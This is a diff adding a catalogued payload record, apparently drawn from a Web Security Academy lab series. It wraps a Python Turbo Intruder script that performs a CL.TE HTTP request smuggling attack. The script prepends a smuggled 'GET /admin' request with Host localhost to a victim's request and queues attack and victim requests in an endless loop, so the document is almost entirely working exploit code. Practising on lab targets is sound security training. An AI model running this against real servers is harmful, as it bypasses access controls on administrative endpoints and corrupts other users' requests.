@@ -1,0 +1,61 @@
+id: wsa/http-request-smuggling/cl_te.py
+title: cl_te.py
+category: Payloads
+tool: null
+vuln_class: Http Request Smuggling
+tags:
+- wsa
+- http-request-smuggling
+- python
+source_repo: Web-Security-Academy-Series
+source_path: http-request-smuggling/cl_te.py
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/http-request-smuggling/cl_te.py
+source_license: GPL-3.0-or-later
+upstream_hash: c7ac486cb48c37b4fae68e82229698d71b4bc65a6910b4972ed77a1e12ae0d31
+ingest_hash: 0a6c89832ee20ea80f7cd98fbb1bcf58ab782fe05d5a923bd148c4eb320f57d3
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # cl_te.py
+
+  ```python
+  # Xploit script to be run in Burp Intruder for the Content Length Transfer Encoding vulnerability
+  def queueRequests(target, wordlists):
+      engine = RequestEngine(endpoint=target.endpoint,
+                             concurrentConnections=5,
+                             requestsPerConnection=1,
+                             resumeSSL=False,
+                             timeout=10,
+                             pipeline=False,
+                             engine=Engine.THREADED,
+                             maxRetriesPerRequest=0
+                             )
+      # This will prefix the victim's request. Edit it to achieve the desired effect.
+      prefix = '''GET /admin HTTP/1.1
+      Host: localhost
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 10
+
+  x='''
+
+      # HTTP uses \r\n for line-endings. Linux uses \n so we need to normalise
+      if '\r' not in prefix:
+          prefix = prefix.replace('\n', '\r\n')
+
+      # The request engine will auto-fix the content-length for us
+      attack = target.req + prefix
+      victim = target.req
+
+      while True:
+
+          engine.queue(attack)
+          for i in range(4):
+              engine.queue(victim)
+              time.sleep(0.05)
+          time.sleep(1)
+
+
+  def handleResponse(req, interesting):
+      table.add(req)
+  ```
